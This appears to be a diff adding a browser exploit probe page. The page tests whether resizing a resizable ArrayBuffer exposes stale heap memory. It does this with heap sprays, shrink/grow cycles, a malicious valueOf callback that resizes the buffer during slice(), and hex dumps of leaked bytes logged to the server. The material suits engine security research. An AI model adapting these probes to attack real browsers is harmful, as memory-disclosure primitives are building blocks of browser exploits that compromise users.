@@ -1,0 +1,232 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S10GR</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:14px;margin-top:10px"></div>
+<script>
+function L(s){try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}}
+function S(s){document.getElementById("s").textContent=s;}
+var BB=new ArrayBuffer(8),FF=new Float64Array(BB),UU=new Uint8Array(BB);
+function hexbuf(u8,off,len){var h="";for(var i=off+len-1;i>=off;i--)h+=("0"+u8[i].toString(16)).slice(-2);return "0x"+h;}
+
+function go(){
+document.getElementById("b").style.display="none";
+S("running...");
+L("=== S10GR: RAB Grow Stale Data Probe ===");
+
+// === Test 1: Basic grow — are new bytes zeroed? ===
+L("--- T1: basic grow check ---");
+try{
+  var rab=new ArrayBuffer(8,{maxByteLength:256});
+  var u8=new Uint8Array(rab);
+  u8[0]=0xAA; u8[1]=0xBB;
+
+  rab.resize(64);
+  u8=new Uint8Array(rab);
+  var stale=0;
+  for(var i=8;i<64;i++){
+    if(u8[i]!==0){stale++;
+      if(stale<=8) L("T1: stale byte at +"+i+": 0x"+u8[i].toString(16));
+    }
+  }
+  L("T1: stale bytes in grow region: "+stale);
+  if(stale>0) L("T1: *** STALE HEAP DATA ON GROW! ***");
+  rab.resize(8);
+}catch(e){L("T1: "+e.message);}
+
+// === Test 2: Heap prime then grow ===
+L("--- T2: heap prime + grow ---");
+try{
+  // Fill heap with identifiable data
+  var spray=[];
+  for(var i=0;i<200;i++){
+    var ab=new ArrayBuffer(64);
+    var v=new Uint8Array(ab);
+    for(var j=0;j<64;j++) v[j]=0x41;
+    spray.push(ab);
+  }
+  L("T2: sprayed 200x64B with 0x41");
+
+  // Free spray
+  spray=null;
+  // GC pressure
+  for(var i=0;i<500;i++) new ArrayBuffer(2048);
+  L("T2: freed spray + GC");
+
+  // Now grow RAB — new region might overlap freed spray memory
+  var rab2=new ArrayBuffer(8,{maxByteLength:256});
+  rab2.resize(64);
+  var u8b=new Uint8Array(rab2);
+  var stale2=0;
+  for(var i=8;i<64;i++){
+    if(u8b[i]!==0){stale2++;
+      if(stale2<=8) L("T2: stale at +"+i+": 0x"+u8b[i].toString(16));
+    }
+  }
+  L("T2: stale bytes: "+stale2);
+  if(stale2>0) L("T2: *** HEAP DATA LEAKED ON GROW! ***");
+}catch(e){L("T2: "+e.message);}
+
+// === Test 3: Shrink then grow — does re-grow expose old data? ===
+L("--- T3: shrink + grow cycle ---");
+try{
+  var rab3=new ArrayBuffer(64,{maxByteLength:256});
+  var u8c=new Uint8Array(rab3);
+  for(var i=0;i<64;i++) u8c[i]=0xDD;
+  L("T3: filled 64B with 0xDD");
+
+  rab3.resize(8);
+  L("T3: shrunk to 8");
+
+  // Spray to overwrite freed region (bytes 8-63 of backing store)
+  var spray2=[];
+  for(var i=0;i<100;i++){
+    var ab=new ArrayBuffer(56);
+    var v=new Uint8Array(ab);
+    for(var j=0;j<56;j++) v[j]=0x42;
+    spray2.push(ab);
+  }
+  L("T3: sprayed 100x56B with 0x42");
+
+  // Now grow back — bytes 8-63 should be zeroed per spec
+  // But if implementation reuses same backing store WITHOUT zeroing...
+  rab3.resize(64);
+  u8c=new Uint8Array(rab3);
+
+  L("T3: after re-grow to 64:");
+  for(var i=0;i<64;i+=8){
+    L("T3: +0x"+i.toString(16)+": "+hexbuf(u8c,i,8));
+  }
+
+  // Check if bytes 8-63 have 0xDD (old data) or 0x42 (spray) or 0x00 (zeroed)
+  var old=0,spr=0,zero=0,other=0;
+  for(var i=8;i<64;i++){
+    if(u8c[i]===0xDD) old++;
+    else if(u8c[i]===0x42) spr++;
+    else if(u8c[i]===0) zero++;
+    else other++;
+  }
+  L("T3: old(0xDD)="+old+" spray(0x42)="+spr+" zero="+zero+" other="+other);
+  if(old>0) L("T3: *** OLD DATA SURVIVED SHRINK+GROW! ***");
+  if(spr>0) L("T3: *** SPRAY DATA IN GROW REGION! ***");
+  if(other>0) L("T3: *** UNKNOWN DATA IN GROW REGION! ***");
+  spray2=null;
+}catch(e){L("T3: "+e.message);}
+
+// === Test 4: slice() with valueOf GROW (expand during slice) ===
+L("--- T4: slice + valueOf grow ---");
+try{
+  var rab4=new ArrayBuffer(8,{maxByteLength:256});
+  var u8d=new Uint8Array(rab4);
+  for(var i=0;i<8;i++) u8d[i]=0xEE;
+
+  // Prime heap near RAB backing store
+  var spray3=[];
+  for(var i=0;i<100;i++){
+    var ab=new ArrayBuffer(248);
+    var v=new Uint8Array(ab);
+    for(var j=0;j<248;j++) v[j]=0x43;
+    spray3.push(ab);
+  }
+
+  var evilEnd={valueOf:function(){
+    rab4.resize(256);
+    L("T4: grew to 256 in valueOf");
+    return 256;
+  }};
+
+  var sliced=rab4.slice(0,evilEnd);
+  L("T4: slice result byteLength="+sliced.byteLength);
+  var su8=new Uint8Array(sliced);
+
+  // Check for non-zero data beyond original 8 bytes
+  var nonzero=0;
+  for(var i=8;i<su8.length;i++){
+    if(su8[i]!==0){nonzero++;
+      if(nonzero<=16) L("T4: nonzero at +"+i+": 0x"+su8[i].toString(16));
+    }
+  }
+  L("T4: nonzero bytes beyond 8: "+nonzero);
+  if(nonzero>0){
+    L("T4: *** STALE DATA IN SLICE AFTER GROW! ***");
+    // Dump interesting regions
+    for(var i=0;i<Math.min(su8.length,128);i+=8){
+      var allZ=true;
+      for(var j=i;j<i+8;j++){if(su8[j]!==0){allZ=false;break;}}
+      if(!allZ) L("T4: +0x"+i.toString(16)+": "+hexbuf(su8,i,8));
+    }
+  }
+  spray3=null;
+}catch(e){L("T4: "+e.message);}
+
+// === Test 5: Rapid shrink/grow cycle to race zeroing ===
+L("--- T5: rapid shrink/grow cycle ---");
+try{
+  var rab5=new ArrayBuffer(256,{maxByteLength:256});
+  var u8e=new Uint8Array(rab5);
+  for(var i=0;i<256;i++) u8e[i]=0xFF;
+  L("T5: filled 256B with 0xFF");
+
+  // Rapid cycles
+  for(var cycle=0;cycle<10;cycle++){
+    rab5.resize(8);
+    rab5.resize(256);
+    u8e=new Uint8Array(rab5);
+    var old=0;
+    for(var i=8;i<256;i++){
+      if(u8e[i]===0xFF) old++;
+    }
+    if(old>0){
+      L("T5: cycle "+cycle+": "+old+" bytes of old 0xFF survived!");
+      L("T5: *** RACE CONDITION IN ZEROING! ***");
+      break;
+    }
+    // Re-fill for next cycle
+    for(var i=0;i<256;i++) u8e[i]=0xFF;
+  }
+  L("T5: completed 10 cycles");
+}catch(e){L("T5: "+e.message);}
+
+// === Test 6: Worker postMessage transfer with RAB ===
+L("--- T6: postMessage RAB ---");
+try{
+  if(typeof Worker!=='undefined'){
+    // Create inline worker
+    var blob=new Blob(['self.onmessage=function(e){self.postMessage({len:e.data.byteLength});}'],{type:'text/javascript'});
+    var url=URL.createObjectURL(blob);
+    var w=new Worker(url);
+
+    var rab6=new ArrayBuffer(64,{maxByteLength:256});
+    var u8f=new Uint8Array(rab6);
+    for(var i=0;i<64;i++) u8f[i]=0xBB;
+
+    w.onmessage=function(e){
+      L("T6: worker received len="+e.data.len);
+      w.terminate();
+    };
+
+    // Try to send RAB to worker (may fail — RAB might not be transferable)
+    try{
+      w.postMessage(rab6);
+      L("T6: postMessage sent");
+    }catch(e2){
+      L("T6: postMessage err: "+e2.message);
+      w.terminate();
+    }
+    URL.revokeObjectURL(url);
+  }else{
+    L("T6: no Worker");
+  }
+}catch(e){L("T6: "+e.message);}
+
+// Wait a bit for worker response, then finish
+setTimeout(function(){
+  S("done");
+  L("=== S10GR DONE ===");
+  try{var x=new XMLHttpRequest();x.open("POST","/report",false);x.setRequestHeader("Content-Type","application/json");x.send('{"type":"s10gr"}');}catch(e){}
+},500);
+}
+</script>
+</body>
+</html>
